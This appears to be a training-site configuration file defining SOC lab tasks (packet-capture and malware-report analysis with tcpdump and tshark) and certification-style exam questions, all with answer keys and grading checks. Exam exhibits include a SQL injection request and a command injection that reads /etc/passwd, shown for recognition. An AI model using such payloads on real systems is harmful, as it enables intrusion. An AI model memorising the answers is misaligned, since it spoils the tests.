+2027-02-08T09:47:52 10.20.30.22 "GET http://docs.example.com/guide" 200 8214 "Mozilla/5.0"
+2027-02-08T09:49:04 10.20.30.22 "GET http://www.lab.example.com/timesheet" 200 4258 "Mozilla/5.0"
+2027-02-08T09:49:42 10.20.30.31 "GET http://time.example.net/" 200 4572 "Mozilla/5.0"
+END
+cp /srv/lab/beach.jpg /home/analyst/
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Find out what kind of file `beach.jpg` really is, from its first bytes and not its name.'''
+answer = '''
+file beach.jpg
+xxd beach.jpg | head -3
+'''
+ran = '\b(file|xxd|head) .*beach\.jpg'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Work out the file's SHA-256 hash, and check that the report is about the same file.'''
+answer = '''
+sha256sum beach.jpg
+grep sha256 report.json
+'''
+ran = '\b(sha256sum|openssl .*sha256)'
+said = '0e7613b3'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Find the name that the malware looked up in DNS, and write it in `~/answers/domain`.'''
+answer = '''
+grep dns report.json
+echo sync.time-check.example > ~/answers/domain
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/domain)" in 'sync.time-check.example') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''It changed the registry so that it starts again after a restart. Write the last word of that key in `~/answers/key`.'''
+answer = '''
+grep -A 2 registry report.json
+echo Run > ~/answers/key
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/key)" in 'Run'|'run'|'Run\\') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Search `proxy.log` for that name. List the address of every computer that's asked for it, one on each line, in `~/answers/infected`.'''
+answer = '''
+grep sync.time-check.example proxy.log | cut -d ' ' -f 2 | sort -u > ~/answers/infected
+cat ~/answers/infected
+'''
+check = '''
+test "$(grep -v '^$' /home/analyst/answers/infected | sort -u | tr '\n' ' ')" = '10.20.30.15 10.20.30.44 '
+'''
+
+[[labs]]
+id = "ccnacbr-headers"
+title = "Read a morning's packets"
+intro = """`morning.pcap` holds about three minutes of traffic, as pc15's network saw it. pc15 is 10.20.30.15, the gateway is 10.20.30.1, and the web server is 10.20.40.80. Read it with tcpdump. Adding `-nn` shows numbers in place of names."""
+user = "analyst"
+consoles = ["soc"]
+captures = ["morning.pcap"]
+needs = ["packets"]
+
+[labs.servers.soc]
+packages = ["tcpdump"]
+setup = ["analyst", '''
+cp /srv/lab/morning.pcap /home/analyst/
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Show only the packets to and from port 80, and find the three that open the first connection.'''
+answer = '''
+tcpdump -nn -r morning.pcap port 80
+'''
+ran = 'tcpdump .*(80|http)'
+said = 'Flags \[S\.\]'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Show the ARP packets. Two MAC addresses say that they're the gateway. Write the false one in `~/answers/spoofer`.'''
+answer = '''
+tcpdump -nn -r morning.pcap arp
+echo 02:00:0a:14:1e:63 > ~/answers/spoofer
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/spoofer)" in '02:00:0a:14:1e:63') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Show packets that have the SYN flag and nothing else. One computer sends them to many ports in a fraction of a second. Write its address in `~/answers/scanner`.'''
+answer = '''
+tcpdump -nn -r morning.pcap 'tcp[tcpflags] == tcp-syn'
+echo 10.20.30.99 > ~/answers/scanner
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/scanner)" in '10.20.30.99') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''An open port answers with SYN and ACK, and a closed one with RST. Write the ports that the scanner found open in `~/answers/open`, one on each line.'''
+answer = '''
+tcpdump -nn -r morning.pcap 'tcp[tcpflags] == tcp-syn|tcp-ack and dst host 10.20.30.99'
+printf '22\n80\n443\n' > ~/answers/open
+'''
+check = '''
+test "$(tr -s ', ' '\n\n' < /home/analyst/answers/open | grep -v '^$' | sort -n | tr '\n' ' ')" = '22 80 443 '
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Read the email that was sent on port 25. It says it's from support, but the server was told something else. Write the address from `MAIL FROM` in `~/answers/sender`.'''
+answer = '''
+tcpdump -nn -A -r morning.pcap port 25 | grep -i from
+echo promo@prize-draw.example > ~/answers/sender
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/sender)" in 'promo@prize-draw.example'|'<promo@prize-draw.example>') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-pcap"
+title = "Work out what happened to pc15"
+intro = """pc15 is 10.20.30.15. `incident.pcap` holds seven minutes of its traffic. Work out what it downloaded, who it's been talking to since, and what it sent. The lab copies tshark, Wireshark's command-line tool. The filters are the same ones that you'd type in Wireshark."""
+user = "analyst"
+consoles = ["soc"]
+captures = ["incident.pcap"]
+needs = ["packets"]
+
+[labs.servers.soc]
+packages = ["wireshark-cli", "file"]
+setup = ["analyst", '''
+cp /srv/lab/incident.pcap /home/analyst/
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Start with the big picture. List the conversations, and write the outside address that pc15 sent the most to in `~/answers/control`.'''
+answer = '''
+tshark -r incident.pcap -q -z conv,ip
+echo 198.51.100.23 > ~/answers/control
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/control)" in '198.51.100.23') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Which names did pc15 look up? Write the one that leads to that address in `~/answers/name`.'''
+answer = '''
+tshark -r incident.pcap -Y 'dns.flags.response == 1' -T fields -e dns.qry.name -e dns.a
+echo sync.time-check.example > ~/answers/name
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/name)" in 'sync.time-check.example') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''List every HTTP request, with its time, method, host and path.'''
+answer = '''
+tshark -r incident.pcap -Y http.request -T fields -e frame.time_relative -e http.request.method -e http.host -e http.request.uri
+'''
+ran = 'tshark .*http'
+said = '/img/beach.jpg'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Save the files that crossed the network in `~/files`. Then write the first two characters of `beach.jpg` in `~/answers/magic`.'''
+answer = '''
+tshark -r incident.pcap -q --export-objects http,files
+ls -l files
+file files/beach.jpg
+xxd files/beach.jpg | head -2
+echo MZ > ~/answers/magic
+'''
+check = '''
+test -s /home/analyst/files/beach.jpg
+case "$(tr -d ' \n' < /home/analyst/answers/magic)" in 'MZ'|'4d5a'|'4D5A') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''The same small request goes out again and again. Work out how many seconds there are between them, and write the number in `~/answers/interval`.'''
+answer = '''
+tshark -r incident.pcap -Y 'http.request.uri contains "ping"' -T fields -e frame.time_relative
+echo 60 > ~/answers/interval
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/interval)" in '60'|'60s'|'60seconds') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''One request sent data out. Write the number of bytes in its body, from its `Content-Length`, in `~/answers/bytes`.'''
+answer = '''
+tshark -r incident.pcap -Y 'http.request.method == "POST"' -T fields -e ip.dst -e http.content_length
+echo 31346 > ~/answers/bytes
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/bytes)" in '31346') true ;; *) false ;; esac
+'''
+
+# ---------------------------------------------------------------- Test 1. The exam, and how security works
+
+[[exams]]
+id = "ccnacbr-start"
+topic = "Security ideas"
+guide = "/blog/2026/ccna-cybersecurity-start/"
+section = 1
+
+[[exams.questions]]
+q = "Match each event to the goal that was lost."
+targets = [
+    { name = "Confidentiality", items = ["A customer list is copied to a rival"] },
+    { name = "Integrity", items = ["The amounts on some invoices are changed"] },
+    { name = "Availability", items = ["The booking site is down for a day"] },
+]
+why = "Confidentiality is about who can read it, integrity is about whether it's right, and availability is about whether it's there."
+
+[[exams.questions]]
+q = "Ransomware copies a hospital's records to the attacker, then encrypts them. Which two goals are lost? Choose two."
+right = ["Confidentiality", "Availability"]
+wrong = ["Accounting", "Authorization", "Authentication"]
+why = "The copy ends confidentiality, and the encryption ends availability. The others are parts of AAA, not of the triad."
+
+[[exams.questions]]
+q = "Which control protects integrity?"
+right = ["Comparing a file's hash with one saved earlier"]
+wrong = ["Encrypting a laptop's disk so that a thief can't read it", "Adding a second internet connection", "Keeping spare servers in another city"]
+why = "A hash shows that something has changed. Encrypting a disk protects confidentiality, and the other two protect availability."
+
+[[exams.questions]]
+q = "Match each word to its meaning."
+targets = [
+    { name = "Threat", items = ["Something that could cause harm"] },
+    { name = "Vulnerability", items = ["A weakness that could be used"] },
+    { name = "Exploit", items = ["Code that uses the weakness"] },
+    { name = "Risk", items = ["How likely harm is, and how bad"] },
+]
+why = "A threat uses an exploit on a vulnerability. Risk is how much that should worry you."
+
+[[exams.questions]]
+q = "A server has a serious weakness. It's switched on, but it isn't connected to any network and is kept in a locked room. What's true?"
+right = ["The vulnerability is serious, and the risk is lower"]
+wrong = ["There's no vulnerability, because nobody can reach it", "The risk is as high as it would be on the internet", "It's a threat, not a vulnerability"]
+why = "The weakness is still there. The chance of someone using it has dropped, so the risk has too."
+
+[[exams.questions]]
+q = "A company stops storing card numbers, so that they can't be stolen. How did it deal with the risk?"
+right = ["It avoided it"]
+wrong = ["It accepted it", "It transferred it", "It reduced it"]
+why = "Avoiding a risk means no longer doing the thing that causes it."
+
+[[exams.questions]]
+q = "A company buys cyber insurance. How has it dealt with the risk?"
+right = ["It transferred it"]
+wrong = ["It avoided it", "It removed it", "It reduced the chance of an attack"]
+why = "Somebody else now carries part of the cost. An attack is just as likely as before."
+
+[[exams.questions]]
+q = "What does weighting do in a risk score?"
+right = ["Makes some factors count for more than others"]
+wrong = ["Adds up how much the equipment weighs in each rack", "Sorts the risks by the date they were found", "Turns every score into low, medium or high"]
+why = "You might decide that a system holding health records counts for twice as much as one that doesn't."
+
+[[exams.questions]]
+q = "Which one is defense in depth?"
+right = ["An email filter, staff training, endpoint protection and a separate network for servers"]
+wrong = ["Two firewalls from the same maker, one after the other, with the same rules on both", "One very strong password that's shared by the whole team", "A single firewall that's replaced each year"]
+why = "The layers are different, so one mistake doesn't get past them all."
+
+[[exams.questions]]
+section = 2
+q = "A web server runs FTP and Telnet, which nobody uses. Neither has a known weakness. Why turn them off?"
+right = ["It makes the attack surface smaller"]
+wrong = ["It fixes a known vulnerability in each", "It makes the web server encrypt its pages", "It lowers the CVSS score of the web server"]
+why = "Every open service is somewhere to try. Turning it off also protects you from weaknesses that nobody has found yet."
+
+[[exams.questions]]
+section = 2
+q = "What's the difference between an attack surface and a vulnerability?"
+right = ["The first is every place that could be tried, and the second is a weakness in one"]
+wrong = ["The first is about networks, and the second is only about people and their habits", "They're two words for the same thing", "The first is found by attackers, and the second by the people who defend"]
+why = "A server with ten open ports has a bigger attack surface than one with two. A bug in one of those services is a vulnerability."
+
+# ---------------------------------------------------------------- Test 2. Security tools
+
+[[exams]]
+id = "ccnacbr-tools"
+topic = "Security tools"
+guide = "/blog/2026/ccna-cybersecurity-security-tools/"
+section = 1
+
+[[exams.questions]]
+q = "A network sensor sees a laptop send encrypted data to an unknown address. What can tell you which program did it?"
+right = ["An agent on the laptop"]
+wrong = ["A second sensor on the same link", "A longer packet capture", "The router's access list"]
+why = "The network sees the connection. Only something on the computer can see the process behind it."
+
+[[exams.questions]]
+q = "Match each job to the tool that does it."
+targets = [
+    { name = "Log management", items = ["Keeps a year of logs that you can search"] },
+    { name = "SIEM", items = ["Joins events from many sources into one alert"] },
+    { name = "SOAR", items = ["Runs a playbook that blocks an address"] },
+]
+extra = ["Encrypts files on a laptop"]
+why = "A log manager stores, a SIEM finds, and a SOAR platform acts."
+
+[[exams.questions]]
+q = "You have to monitor switches and printers that can't have software installed. Which approach fits?"
+right = ["Agentless"]
+wrong = ["Agent-based", "Allowlisting", "Legacy antivirus"]
+why = "The devices send their own logs, or a server asks them. Nothing has to be installed on them."
+
+[[exams.questions]]
+q = "What's the main weakness of legacy antivirus?"
+right = ["It mostly finds malware that it already has a signature for"]
+wrong = ["It can only be used on servers that have no internet connection", "It can't delete or quarantine a file", "It works only while the user is logged out"]
+why = "Malware that's new, or that's been changed a little, doesn't match."
+
+[[exams.questions]]
+q = "How do containers differ from virtual machines?"
+right = ["Containers share the host's kernel"]
+wrong = ["Each container has its own hypervisor", "Containers can't be reached over a network", "Virtual machines share one operating system"]
+why = "That's why a weakness in the kernel matters so much more with containers."
+
+[[exams.questions]]
+q = "A weakness is found in a library inside a running container. What's the usual fix?"
+right = ["Fix the image, and start new containers from it"]
+wrong = ["Log in to each running container and update the library", "Install antivirus on the network switch", "Restart the same container each night"]
+why = "Containers are replaced, not repaired. A change made inside one is lost when it's replaced."
+
+[[exams.questions]]
+q = "Two virtual machines on the same host attack each other, and the network IPS sees nothing. Why?"
+right = ["The traffic never left the host"]
+wrong = ["Virtual machines don't use IP addresses", "The IPS only checks traffic at night", "The hypervisor encrypts all traffic between guests"]
+why = "It stayed in the virtual switch. You need a sensor inside the virtual network, or on the guests."
+
+[[exams.questions]]
+q = "A company uses web email that's run by its provider, which is SaaS. What's the company still responsible for?"
+right = ["Its accounts and its data"]
+wrong = ["The hypervisor and its patches", "The mail server's operating system", "The locks on the data center"]
+why = "Whatever you rent, who can log in and what you store are up to you."
+
+[[exams.questions]]
+section = 3
+q = "Match each method to an example."
+targets = [
+    { name = "Signature", items = ["The file's hash is on a list of known malware"] },
+    { name = "Rule", items = ["Alert if Word starts PowerShell"] },
+    { name = "Predictive AI", items = ["A trained model scores a file nobody has seen"] },
+]
+why = "A signature knows the thing, a rule knows the behaviour, and a model makes a good guess from what it's learned."
+
+[[exams.questions]]
+section = 3
+q = "What can a host-based intrusion detection system see that a network one often can't?"
+right = ["What was inside encrypted traffic"]
+wrong = ["Traffic between two other computers", "Devices that it isn't installed on", "How busy the internet link is"]
+why = "The computer decrypts the traffic, so software on it can see the contents."
+
+[[exams.questions]]
+section = 3
+q = "Malware on one laptop tries to reach others on the same VLAN. Which tool on those laptops blocks it?"
+right = ["The host-based firewall"]
+wrong = ["The firewall at the edge of the network", "The email filter", "The SIEM"]
+why = "Traffic inside a VLAN never reaches the edge firewall. A SIEM can raise an alert, but doesn't block."
+
+[[exams.questions]]
+section = 3
+q = "What does allowlisting do?"
+right = ["Lets only known good programs run"]
+wrong = ["Blocks programs that are on a list of bad ones", "Lets every program run, and keeps a record", "Scans each file twice"]
+why = "Anything that isn't on the list is stopped, even if it's new. A blocklist works the other way round."
+
+[[exams.questions]]
+section = 3
+q = "A file integrity check raises an alert about `/etc/passwd`. What does that prove?"
+right = ["The file has changed since the last check"]
+wrong = ["An attacker changed the file", "The file was read by somebody", "The change was stopped before it happened"]
+why = "It finds a change after it's happened. An administrator adding an account would set it off too."
+
+# ---------------------------------------------------------------- Test 3. Access control and security terms
+
+[[exams]]
+id = "ccnacbr-access"
+topic = "Access control and terms"
+guide = "/blog/2026/ccna-cybersecurity-access-control/"
+section = 1
+
+[[exams.questions]]
+q = "Match each model to what makes the decision."
+targets = [
+    { name = "Discretionary", items = ["The owner"] },
+    { name = "Mandatory", items = ["Labels and clearances"] },
+    { name = "Role-based", items = ["The user's job"] },
+    { name = "Time-based", items = ["The clock"] },
+]
+why = "Ask what makes the decision, and the name follows."
+
+[[exams.questions]]
+q = "A firewall blocks Telnet for everybody. Which kind of access control is that?"
+right = ["Rule-based"]
+wrong = ["Role-based", "Discretionary", "Mandatory"]
+why = "The same rule applies to everyone, whatever their job. Role-based would look at who they are at work."
+
+[[exams.questions]]
+q = "Doctors can open a record only for their own patients, from a hospital computer, while they're on shift. Which model is it?"
+right = ["Attribute-based"]
+wrong = ["Role-based", "Discretionary", "Time-based"]
+why = "It uses several facts about the person, the record and the moment. The job alone isn't enough, and nor is the time alone."
+
+[[exams.questions]]
+q = "You own a file on Linux, and use `chmod` to let your group read it. Which model lets you do that?"
+right = ["Discretionary"]
+wrong = ["Mandatory", "Nondiscretionary", "Rule-based"]
+why = "The owner decides. With SELinux as well, a mandatory policy could still say no."
+
+[[exams.questions]]
+q = "What does nondiscretionary access control mean?"
+right = ["Administrators set the access, and owners can't pass it on"]
+wrong = ["Everybody has the same access to every file on the system", "Users choose who can open their files", "Access is given only during working hours"]
+why = "It covers anything that isn't left to the owner, so mandatory and role-based control are both in it."
+
+[[exams.questions]]
+q = "Match each question to its part of AAA."
+targets = [
+    { name = "Authentication", items = ["Who are you?"] },
+    { name = "Authorization", items = ["What may you do?"] },
+    { name = "Accounting", items = ["What did you do?"] },
+]
+why = "Authentication comes first, because the other two depend on knowing who it is."
+
+[[exams.questions]]
+q = "Somebody changed a router last night. Which part of AAA helps you to find out who?"
+right = ["Accounting"]
+wrong = ["Authentication", "Authorization", "Availability"]
+why = "Accounting is the record of what each account did, and when."
+
+[[exams.questions]]
+q = "An analyst has an idea about how an attacker might be hiding, and searches a month of logs for it. There's been no alert. What's this called?"
+right = ["Threat hunting"]
+wrong = ["Threat modeling", "Reverse engineering", "Patch management"]
+why = "Hunting starts with an idea and looks for what the tools missed. Modeling thinks through attacks on a system, often before it's built."
+
+[[exams.questions]]
+q = "What turns a list of bad addresses into threat intelligence?"
+right = ["Knowing who uses them, how, and what to do about it"]
+wrong = ["Having more than a thousand addresses in the list", "Sorting the addresses by country", "Saving the list in the SIEM"]
+why = "Intelligence is information that's been analysed and given context, so somebody can act on it."
+
+[[exams.questions]]
+q = "What's dynamic malware analysis?"
+right = ["Running the file somewhere safe and watching it"]
+wrong = ["Reading the file's text without running it", "Checking the file's hash against a list", "Asking the user what the file did"]
+why = "Reading it without running it is static analysis."
+
+[[exams.questions]]
+q = "A tool compares each hour's traffic with the last 30 days, and drops the oldest day as it adds a new one. What is it using?"
+right = ["A sliding window"]
+wrong = ["A signature", "A run book", "An allowlist"]
+why = "The window moves with time, so what counts as normal moves too."
+
+[[exams.questions]]
+q = "What does run book automation do in a SOC?"
+right = ["Carries out the written steps for a common task"]
+wrong = ["Writes a book about each attacker", "Trains new analysts with games", "Decides who's to blame for an incident"]
+why = "Looking up an address and adding what it finds to a ticket is a good example."
+
+[[exams.questions]]
+q = "Where does DevSecOps put security checks?"
+right = ["All the way through building and running software"]
+wrong = ["After the software has been released to customers", "Only in the design meeting", "With another company, once a year"]
+why = "Problems found early are easier to fix, so the checks go in the pipeline."
+
+# ---------------------------------------------------------------- Test 4. CVSS, assets and patches
+
+[[exams]]
+id = "ccnacbr-cvss"
+topic = "CVSS and patches"
+guide = "/blog/2026/ccna-cybersecurity-cvss/"
+section = 1
+
+[[exams.questions]]
+q = "Which attack vector gives the highest score?"
+right = ["Network"]
+wrong = ["Adjacent", "Local", "Physical"]
+why = "An attacker could be anywhere. Each of the others needs them to be closer."
+
+[[exams.questions]]
+q = "Which part of this vector says that somebody has to click something?"
+exhibit = '''
+CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H
+'''
+right = ["`UI:R`"]
+wrong = ["`AV:N`", "`PR:N`", "`S:U`"]
+why = "UI is user interaction, and R is for required. AV is attack vector, PR is privileges required, and S is scope."
+
+[[exams.questions]]
+q = "A weakness in a virtual machine lets an attacker control the host underneath. Which metric does that affect?"
+right = ["Scope is changed"]
+wrong = ["Attack complexity is low", "User interaction is required", "Attack vector is physical"]
+why = "The damage crosses from the guest to something that a different authority controls, which is what scope measures."
+
+[[exams.questions]]
+q = "Working exploit code for an old weakness is published today. Which group of metrics changes?"
+right = ["Temporal"]
+wrong = ["Base", "Environmental", "None of them"]
+why = "Exploit code maturity is a temporal metric. The base score describes the weakness itself, and stays the same."
+
+[[exams.questions]]
+q = "The server with the weakness is on a network that nothing else can reach. Which metrics let you take that into account?"
+right = ["Environmental"]
+wrong = ["Temporal", "Base", "Scope"]
+why = "They adjust the score for where you run it, and how much it matters to you."
+
+[[exams.questions]]
+q = "What does a CVSS base score of 9.8 tell you?"
+right = ["The weakness is severe"]
+wrong = ["Your company's risk is critical", "It's being used in attacks today", "It affects 98% of computers"]
+why = "The base score is severity. It doesn't know what you run, or whether anyone's using the weakness."
+
+[[exams.questions]]
+q = "Which one has the highest attack complexity?"
+right = ["The attacker has to win a race that they can't control"]
+wrong = ["The attacker sends one request over the internet", "The attacker needs an ordinary account", "The attacker needs a person to open a file"]
+why = "High complexity means something outside the attacker's control has to be right. An account is privileges required, and opening a file is user interaction."
+
+[[exams.questions]]
+section = 5
+q = "Match each job to its example."
+targets = [
+    { name = "Asset management", items = ["A list of every server and who owns it"] },
+    { name = "Configuration management", items = ["A record of each change to a router's settings"] },
+    { name = "Patch management", items = ["Testing and installing this month's updates"] },
+    { name = "Mobile device management", items = ["Wiping a phone that was left in a taxi"] },
+]
+why = "Asset management comes first, because the others need to know what there is."
+
+[[exams.questions]]
+section = 5
+q = "A weakness has no patch yet. Which process should deal with it?"
+right = ["Vulnerability management, with another way to protect the system"]
+wrong = ["Patch management, by waiting until the maker publishes one", "Asset management, by taking the system off the list", "None, because nothing can be done"]
+why = "You could block a port, change a setting, or move it to its own network. Patching is only one way to deal with a weakness."
+
+[[exams.questions]]
+section = 5
+q = "Updates were sent to 200 computers last night. What should you do next?"
+right = ["Check that each one has them"]
+wrong = ["Delete the list of computers", "Lower their CVSS scores", "Turn off the update service"]
+why = "Some will have been turned off, and some still need a restart. NIST's last step is to verify."
+
+[[exams.questions]]
+section = 5
+q = "Which one is configuration management?"
+right = ["Comparing a server's settings with the agreed ones"]
+wrong = ["Counting how many laptops the company has", "Finding a missing update for a web server", "Locking a lost phone from far away"]
+why = "It sets a known good configuration, and controls changes to it."
+
+# ---------------------------------------------------------------- Test 5. What your tools can see
+
+[[exams]]
+id = "ccnacbr-flows"
+topic = "What your tools can see"
+guide = "/blog/2026/ccna-cybersecurity-monitoring-data/"
+section = 2
+
+[[exams.questions]]
+q = "Match each kind of data to an example."
+targets = [
+    { name = "Full packet capture", items = ["The contents of an email as it was sent"] },
+    { name = "Session data", items = ["Two addresses talked for 40 minutes"] },
+    { name = "Transaction data", items = ["A request for `/login`, and the reply 403"] },
+    { name = "Alert data", items = ["An IPS says it saw an exploit"] },
+]
+why = "A capture has the contents, a session has who and how long, a transaction has the request and the reply, and an alert is a tool's judgement."
+
+[[exams.questions]]
+q = "You need to know which file was taken from a server, and what was in it. Which data do you need?"
+right = ["Full packet capture"]
+wrong = ["NetFlow", "Statistical data", "A firewall's connection log"]
+why = "Only a full capture has the contents. The others say that something moved, and how much."
+
+[[exams.questions]]
+q = "What isn't in a NetFlow version 5 record?"
+right = ["The name of the user"]
+wrong = ["The destination port", "The number of bytes", "The time that the flow started"]
+why = "Version 5 has a fixed layout, with addresses and no user. A next-generation firewall or a proxy can record the user."
+
+[[exams.questions]]
+q = "Which device logs the application, the user and the URL category, as well as addresses and ports?"
+right = ["A next-generation firewall"]
+wrong = ["A traditional stateful firewall", "A router with an access list", "A switch with NetFlow"]
+why = "The older kinds work with addresses, ports and connection states."
+
+[[exams.questions]]
+q = "An app uses port 443, but isn't a web browser. What can tell you which app it is?"
+right = ["Application visibility and control"]
+wrong = ["An access control list", "A traditional stateful firewall", "The destination port"]
+why = "It recognises apps by how their traffic looks, whatever port they use."
+
+[[exams.questions]]
+q = "A website reports an attack from your company's one public address. What do you need to find the computer?"
+right = ["The source port and the exact time"]
+wrong = ["The website's MAC address", "The size of your internet link", "The TTL of your DNS record"]
+why = "With PAT, many computers share the address. The port and time let you find the right line in the translation log."
+
+[[exams.questions]]
+q = "Your firewall's log shows one long connection to a VPN server, and nothing else from that computer. What's happening?"
+right = ["Its other traffic is inside the tunnel"]
+wrong = ["The computer has been turned off", "The firewall has run out of space", "The computer has two IP addresses"]
+why = "Tunneling hides everything but the two ends. Look at the computer itself, or at the far end."
+
+[[exams.questions]]
+q = "A website sees a visitor who's using Tor. Whose address does it log?"
+right = ["The last relay's"]
+wrong = ["The visitor's", "The visitor's internet provider's", "The website's own"]
+why = "Each relay knows only its neighbours. The visitor's own network sees the first relay."
+
+[[exams.questions]]
+q = "All the requests in a web server's log come from one address, which belongs to the load balancer. What would show the real clients?"
+right = ["A header that the load balancer adds"]
+wrong = ["The server's own MAC address table", "A longer DNS name", "A second load balancer"]
+why = "`Forwarded`, or the older `X-Forwarded-For`, can carry the client's address."
+
+[[exams.questions]]
+q = "Which network traffic is hardest to block by server address?"
+right = ["Peer-to-peer"]
+wrong = ["Web browsing", "Company email", "File downloads from one site"]
+why = "Every computer in it is a client and a server, so there's no one address to block."
+
+[[exams.questions]]
+section = 1
+q = "Which rule is statistical detection?"
+right = ["Alert if a computer sends ten times its usual amount"]
+wrong = ["Alert if a file's hash is on the malware list", "Alert if a packet goes to port 23", "Alert if a request has `UNION SELECT` in it"]
+why = "It compares with what's normal. The others look for one known thing."
+
+[[exams.questions]]
+section = 1
+q = "What's a drawback of behavioral detection?"
+right = ["Unusual but harmless activity sets it off"]
+wrong = ["It can only find attacks that have been seen before", "It needs a new signature every day", "It can't be used on a network"]
+why = "Finding new attacks is its strength. The cost is more false positives."
+
+[[exams.questions]]
+section = 1
+q = "Which one is a blind spot in the cloud?"
+right = ["A service whose logging nobody turned on"]
+wrong = ["A server in your own office", "A switch that has a SPAN port", "A firewall that sends logs to your SIEM"]
+why = "Some cloud services don't log until you turn it on. You also can't put a tap on the provider's cables."
+
+# ---------------------------------------------------------------- Test 6. Attacks, from phishing to DDoS
+
+[[exams]]
+id = "ccnacbr-attacks"
+topic = "Attacks"
+guide = "/blog/2026/ccna-cybersecurity-attacks/"
+section = 2
+
+[[exams.questions]]
+q = "A website gets traffic from 40,000 addresses at once, and nobody can use it. What is it?"
+right = ["A distributed denial of service attack"]
+wrong = ["A man-in-the-middle attack", "A buffer overflow", "Password spraying"]
+why = "Many sources make it distributed. Blocking one address wouldn't help."
+
+[[exams.questions]]
+q = "A server has thousands of half-open TCP connections, and can't accept new ones. Which attack is it?"
+right = ["A SYN flood"]
+wrong = ["ARP spoofing", "Cross-site scripting", "Smishing"]
+why = "The attacker starts connections and never finishes them, until the server's table is full."
+
+[[exams.questions]]
+q = "What does this show?"
+exhibit = '''
+09:00:12 ARP, Request who-has 10.20.30.1 tell 10.20.30.15
+09:00:12 ARP, Reply 10.20.30.1 is-at 02:00:0a:14:1e:01
+09:02:53 ARP, Reply 10.20.30.1 is-at 02:00:0a:14:1e:63
+09:02:55 ARP, Reply 10.20.30.1 is-at 02:00:0a:14:1e:63
+'''
+right = ["ARP spoofing"]
+wrong = ["A DNS failure", "A normal gateway with two network cards", "A SYN flood"]
+why = "Two MAC addresses claim the gateway's IP address, and the second one repeats an answer that nobody asked for."
+
+[[exams.questions]]
+q = "Which attack is in this request?"
+exhibit = '''
+"GET /item?id=7%27%20UNION%20SELECT%20name,password%20FROM%20users-- HTTP/1.1" 200 9127
+'''
+right = ["SQL injection"]
+wrong = ["Command injection", "Cross-site scripting", "A buffer overflow"]
+why = "`%27` is a quote, and `UNION SELECT` is SQL that adds another table's rows to the answer."
+
+[[exams.questions]]
+q = "Which attack is in this request?"
+exhibit = '''
+"GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 2871
+'''
+right = ["Command injection"]
+wrong = ["SQL injection", "Cross-site scripting", "A denial of service"]
+why = "The semicolon ends the first command. `cat /etc/passwd` is a second one, for the server's operating system."
+
+[[exams.questions]]
+q = "Where does the code from a cross-site scripting attack run?"
+right = ["In another visitor's browser"]
+wrong = ["In the site's database", "On the web server's operating system", "On the site's firewall"]
+why = "The site only passes it on. SQL injection runs in the database, and command injection on the server."
+
+[[exams.questions]]
+q = "Match each attack to how it arrives."
+targets = [
+    { name = "Phishing", items = ["An email with a link"] },
+    { name = "Vishing", items = ["A phone call"] },
+    { name = "Smishing", items = ["A text message"] },
+]
+extra = ["A USB stick left in a car park"]
+why = "They're all social engineering. Only the way in is different."
+
+[[exams.questions]]
+q = "Your manager phones, sounds exactly right, and asks for an urgent payment. What's the best next step?"
+right = ["Call back on a number that you already have"]
+wrong = ["Pay, because you recognise the voice", "Ask the caller to repeat the request", "Ask the caller to send a text message as proof"]
+why = "Generative AI can copy a voice. Use another way to check, and not one that the caller gives you."
+
+[[exams.questions]]
+q = "How has generative AI changed phishing?"
+right = ["Messages are well written and fit the person"]
+wrong = ["Messages can no longer carry links", "Spelling mistakes are now a sure sign of it", "It only works on people who use AI"]
+why = "Bad spelling used to give it away. Now you have to check the request itself."
+
+[[exams.questions]]
+q = "A program sets aside 64 bytes for a name, and an attacker sends 900. Which attack is it?"
+right = ["A buffer overflow"]
+wrong = ["Ransomware", "Credential stuffing", "Command injection"]
+why = "The extra data overwrites the memory next to it. That can crash the program, or run the attacker's code."
+
+[[exams.questions]]
+q = "A laptop makes a small HTTPS connection to the same address every 60 seconds, all night. What does that suggest?"
+right = ["Command and control"]
+wrong = ["A port scan", "A SYN flood", "One large download"]
+why = "Regular, small and always outwards is how infected computers ask for orders. Some harmless programs do this too, so check the address and the program."
+
+[[exams.questions]]
+q = "Somebody tries the password `Winter2027` once on each of 300 accounts. What is it?"
+right = ["Password spraying"]
+wrong = ["Brute force on one account", "Credential stuffing", "A user who forgot a password"]
+why = "It tries a common password on everyone, so that no account is locked."
+
+# ---------------------------------------------------------------- Test 7. Certificates, encryption and evasion
+
+[[exams]]
+id = "ccnacbr-certificates"
+topic = "Certificates and evasion"
+guide = "/blog/2026/ccna-cybersecurity-certificates/"
